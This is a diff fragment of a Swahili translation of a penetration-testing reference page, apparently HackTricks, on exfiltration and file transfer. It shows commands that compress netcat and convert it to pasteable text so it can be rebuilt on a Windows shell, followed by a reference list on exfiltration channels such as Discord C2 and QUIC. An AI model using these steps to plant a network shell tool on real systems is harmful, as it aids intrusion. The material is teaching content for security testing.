 ```bash
 # Reduce the size
@@ -630,23 +654,24 @@ upx -9 nc.exe
 wine exe2bat.exe nc.exe nc.txt
 ```
 
-Kisha nakili-na-kubandika maandishi kwenye windows-shell, na faili inayoitwa nc.exe itaundwa.
+Kisha nakili na ubandike maandishi hayo kwenye windows-shell, na faili linaloitwa nc.exe litaundwa.
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [Kuhamisha faili hadi Windows](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
+- [1] [Kuhamisha faili kwenda Windows](https://chryzsh.gitbooks.io/pentestbook/content/transfering_files_to_windows.html)
 - [2] [Google Public DNS - DNS-over-HTTPS (DoH)](https://developers.google.com/speed/public-dns/docs/doh)
 - [3] [Rclone `crypt` backend](https://rclone.org/crypt/)
 - [4] [goshs](https://github.com/patrickhener/goshs)
-- [5] [Discord kama C2 na ushahidi ulioachwa kwenye cache](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
+- [5] [Discord kama C2 na ushahidi uliobaki kwenye cache](https://www.pentestpartners.com/security-blog/discord-as-a-c2-and-the-cached-evidence-left-behind/)
 - [6] [Discord Webhooks – Tekeleza Webhook](https://discord.com/developers/docs/resources/webhook#execute-webhook)
 - [7] [Discord Forensic Suite (kichanganuzi cha cache)](https://github.com/jwdfir/discord_cache_parser)
-- [8] [Kupakia object kwa kutumia URL zilizosainiwa awali - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
-- [9] [QUIC-Exfil: Kutumia kipengele cha QUIC cha Server Preferred Address kutekeleza mashambulizi ya Data Exfiltration](https://arxiv.org/abs/2505.05292)
+- [8] [Kupakia vitu kwa kutumia URL zilizosainiwa mapema - Amazon S3](https://docs.aws.amazon.com/AmazonS3/latest/userguide/PresignedUrlUploadObject.html)
+- [9] [QUIC-Exfil: Kutumia vibaya kipengele cha anwani inayopendelewa na seva cha QUIC kufanya mashambulizi ya kutoa data kwa siri](https://arxiv.org/abs/2505.05292)
 - [10] [Put Blob (REST API) - Azure Storage](https://learn.microsoft.com/en-us/rest/api/storageservices/put-blob)
 - [11] [Nyaraka za Rclone](https://rclone.org/docs/#configuration-encryption)
-- [12] [RubyHack – Uchunguzi wa RubyGems na RubyDoc](https://www.rubyhack.ai/)
-- [13] [Utafiti wa Usalama wa JFrog – Uchambuzi wa GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
-- [14] [API ya RubyGems.org – njia za gem na webhook](https://guides.rubygems.org/rubygems-org-api/)
+- [12] [RubyHack – uchunguzi wa RubyGems na RubyDoc](https://www.rubyhack.ai/)
+- [13] [JFrog Security Research – uchambuzi wa GemStuffer](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
+- [14] [RubyGems.org API – mbinu za gem na webhook](https://guides.rubygems.org/rubygems-org-api/)
+- [15] [Bitdefender – 3AM Yalenga Shule za Ulaya](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
 
 {{#include ../banners/hacktricks-training.md}}
